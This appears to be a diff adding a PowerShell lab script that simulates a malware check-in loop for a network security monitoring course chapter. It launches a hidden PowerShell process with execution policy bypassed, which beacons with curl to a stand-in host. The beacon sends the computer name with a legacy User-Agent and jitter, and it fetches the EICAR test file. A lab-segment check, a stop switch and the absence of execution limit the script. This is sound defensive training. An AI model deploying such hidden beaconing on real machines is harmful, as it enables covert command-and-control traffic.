@@ -1,0 +1,106 @@
+<#
+.SYNOPSIS
+    L1-05: harmless lab simulation of a "check-in" loop with a legacy User-Agent, for the NSM chapter.
+
+.DESCRIPTION
+    -Start  writes a small loop script to %LOCALAPPDATA%\KbUpd\kbupd.ps1 and starts it hidden:
+              powershell.exe -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -File <that path>
+            The loop:
+              1. waits -InitialDelay seconds (real stagers often wait before first contact; the alert time is
+                 therefore NOT the infection time - chapter section 4),
+              2. GET http://dl.kb-update-check.test/gate.php?h=<COMPUTERNAME>&v=2.4 with curl.exe and the
+                 User-Agent "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1; SV1)",
+              3. on the first round only, downloads /dl/kb5071959.bin (the EICAR AV test string) into the same
+                 folder. Microsoft Defender detects and quarantines it (events 1116 and 1117) - nothing runs,
+              4. repeats every -Interval seconds with +-10 % jitter, -Count times, then exits by itself.
+    -Stop   kills the loop and deletes the folder.
+    -Status shows whether the loop runs and what is in the folder.
+
+    What it is NOT: it does not persist, does not run anything it downloads, does not touch other hosts, and it
+    refuses to start unless the name resolves into the isolated attacker segment 10.10.99.0/24.
+    The delivery step of the scenario (wscript.exe running a .js from Downloads) is NOT simulated; the chapter
+    shows it only as constructed evidence.
+
+.EXAMPLE
+    # WS01, as CORP\m.ahmadi, normal (non-elevated) Windows PowerShell 5.1. Lab timing (fast):
+    .\L1-05-Invoke-UaSimulation.ps1 -Start -InitialDelay 30 -Interval 60 -Count 6
+    .\L1-05-Invoke-UaSimulation.ps1 -Status
+    .\L1-05-Invoke-UaSimulation.ps1 -Stop
+
+.NOTES
+    Chapter L1-05, section 3.3. Requires L1-05-Set-LabDnsZone.ps1 -Install on DC01 and
+    L1-05-lab-http-server.py on 10.10.99.5. Take snapshots of WS01 first (L1-03-pve-snapshots.sh).
+    curl.exe is built into Windows 10 1803+ and Windows 11 (C:\Windows\System32\curl.exe).
+#>
+[CmdletBinding(DefaultParameterSetName = 'Status')]
+param(
+    [Parameter(ParameterSetName = 'Start')][switch]$Start,
+    [Parameter(ParameterSetName = 'Stop')][switch]$Stop,
+    [Parameter(ParameterSetName = 'Status')][switch]$Status,
+    [string]$Server = 'dl.kb-update-check.test',
+    [int]$InitialDelay = 300,
+    [int]$Interval = 300,
+    [ValidateRange(1, 50)][int]$Count = 12
+)
+
+Set-StrictMode -Version 2.0
+$ErrorActionPreference = 'Stop'
+
+$dir    = Join-Path $env:LOCALAPPDATA 'KbUpd'
+$loop   = Join-Path $dir 'kbupd.ps1'
+$ua     = 'Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1; SV1)'
+
+function Get-LoopProcess {
+    Get-CimInstance Win32_Process -Filter "Name = 'powershell.exe'" |
+        Where-Object { $_.CommandLine -and $_.CommandLine -like '*KbUpd\kbupd.ps1*' }
+}
+
+switch ($PSCmdlet.ParameterSetName) {
+    'Start' {
+        $ips = @(Resolve-DnsName $Server -Type A -DnsOnly -ErrorAction Stop | Where-Object { $_.Type -eq 'A' } | ForEach-Object { $_.IPAddress })
+        if ($ips.Count -eq 0 -or ($ips | Where-Object { $_ -notmatch '^10\.10\.99\.\d{1,3}$' })) {
+            throw "Refusing: $Server resolves to '$($ips -join ',')', not only to the attacker segment 10.10.99.0/24."
+        }
+        if (Get-LoopProcess) { throw 'The loop is already running. Use -Stop first.' }
+        New-Item -ItemType Directory -Path $dir -Force | Out-Null
+
+        # The loop script. Values are baked in so the hidden process needs no parameters.
+        $body = @"
+# L1-05 LAB SIMULATION - harmless check-in loop. Created by L1-05-Invoke-UaSimulation.ps1. Delete with -Stop.
+`$ua = '$ua'
+`$srv = '$Server'
+Start-Sleep -Seconds $InitialDelay
+for (`$i = 1; `$i -le $Count; `$i++) {
+    & "`$env:SystemRoot\System32\curl.exe" -s -m 10 -A `$ua "http://`$srv/gate.php?h=`$env:COMPUTERNAME&v=2.4" | Out-Null
+    if (`$i -eq 1) {
+        & "`$env:SystemRoot\System32\curl.exe" -s -m 10 -A `$ua -o "$dir\kb5071959.bin" "http://`$srv/dl/kb5071959.bin" | Out-Null
+    }
+    if (`$i -lt $Count) {
+        `$j = Get-Random -Minimum ([int]($Interval * 0.9)) -Maximum ([int]($Interval * 1.1) + 1)
+        Start-Sleep -Seconds `$j
+    }
+}
+"@
+        Set-Content -Path $loop -Value $body -Encoding ASCII
+        $p = Start-Process -FilePath "$env:SystemRoot\System32\WindowsPowerShell\v1.0\powershell.exe" `
+                -ArgumentList "-NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -File `"$loop`"" `
+                -WindowStyle Hidden -PassThru
+        $t = (Get-Date).ToUniversalTime().ToString('yyyy-MM-ddTHH:mm:ssZ')
+        Write-Host "L1-05 simulation started at $t on $env:COMPUTERNAME (PID $($p.Id))."
+        Write-Host "First contact in about $InitialDelay s, then every $Interval s +-10 %, $Count rounds. Server: $Server ($($ips -join ','))"
+        Write-Host 'Expected: SO Alerts SID 1130020/1130021/1130022, Zeek conn/http/dns/files, Defender 1116/1117 for kb5071959.bin.'
+    }
+    'Stop' {
+        $procs = @(Get-LoopProcess)
+        foreach ($pr in $procs) { Stop-Process -Id $pr.ProcessId -Force; Write-Host "Stopped PID $($pr.ProcessId)" }
+        if ($procs.Count -eq 0) { Write-Host 'No loop process running.' }
+        if (Test-Path $dir) { Remove-Item $dir -Recurse -Force; Write-Host "Removed $dir" }
+    }
+    default {
+        $procs = @(Get-LoopProcess)
+        if ($procs.Count) { $procs | Select-Object ProcessId, ParentProcessId, CommandLine | Format-List }
+        else { Write-Host 'Loop: not running.' }
+        if (Test-Path $dir) { Get-ChildItem $dir | Select-Object Name, Length, LastWriteTimeUtc | Format-Table -AutoSize }
+        else { Write-Host "$dir : not present." }
+    }
+}
